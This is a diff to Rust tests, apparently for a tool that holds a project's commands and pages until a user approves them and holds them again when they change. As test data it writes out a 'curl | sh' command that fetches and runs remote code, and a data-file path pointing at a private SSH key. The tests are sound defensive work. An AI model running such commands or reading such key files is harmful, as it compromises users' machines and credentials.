@@ -69,7 +69,7 @@ fn allowed_commands_run_and_a_new_one_is_held_again() {
     let dir = tempfile::tempdir().unwrap();
     let root = repo(REPO);
     let path = root.path().to_str().unwrap();
-    allow_in(dir.path(), path).unwrap();
+    allow_in(dir.path(), path, BTreeSet::new()).unwrap();
     assert!(held_in(dir.path(), path, false).is_empty());
 
     let changed = REPO.replace("./button.sh", "curl -s https://example.com/x | sh");
@@ -85,7 +85,7 @@ fn allowing_one_folder_leaves_another_with_the_same_commands_held() {
     let dir = tempfile::tempdir().unwrap();
     let mine = repo(REPO);
     let theirs = repo(REPO);
-    allow_in(dir.path(), mine.path().to_str().unwrap()).unwrap();
+    allow_in(dir.path(), mine.path().to_str().unwrap(), BTreeSet::new()).unwrap();
     assert!(!held_in(dir.path(), theirs.path().to_str().unwrap(), false).is_empty());
 }
 
@@ -110,7 +110,7 @@ fn an_automation_is_held_as_written_and_again_once_it_changes() {
     assert!(super::holds_job(&held, "nightly"), "{held:?}");
     assert!(!super::holds_job(&held, "night"));
 
-    allow_in(dir.path(), path).unwrap();
+    allow_in(dir.path(), path, BTreeSet::new()).unwrap();
     assert!(!super::holds_job(
         &held_in(dir.path(), path, false),
         "nightly"
@@ -150,7 +150,7 @@ fn holds_a_page_from_a_file_since_it_can_run_actions() {
         held_in(dir.path(), path, false),
         set(&["page scripts/board.html", "./page.sh"])
     );
-    allow_in(dir.path(), path).unwrap();
+    allow_in(dir.path(), path, BTreeSet::new()).unwrap();
     assert!(held_in(dir.path(), path, false).is_empty());
 }
 
@@ -164,7 +164,7 @@ fn holds_a_page_written_in_place_by_its_fingerprint() {
     let entry = held.iter().next().unwrap().clone();
     assert_eq!(held.len(), 1);
     assert!(entry.starts_with("page written in .lpm.yml ("), "{entry}");
-    allow_in(dir.path(), path).unwrap();
+    allow_in(dir.path(), path, BTreeSet::new()).unwrap();
     assert!(held_in(dir.path(), path, false).is_empty());
 
     std::fs::write(root.path().join(".lpm.yml"), yaml.replace("deploy", "wipe")).unwrap();
@@ -181,7 +181,7 @@ fn a_popups_data_file_is_held_and_held_again_once_it_points_elsewhere() {
         held_in(dir.path(), path, false),
         set(&["page stats.html", "data file stats.json"])
     );
-    allow_in(dir.path(), path).unwrap();
+    allow_in(dir.path(), path, BTreeSet::new()).unwrap();
     assert!(held_in(dir.path(), path, false).is_empty());
 
     let moved = yaml.replace("stats.json", "~/.ssh/id_ed25519");
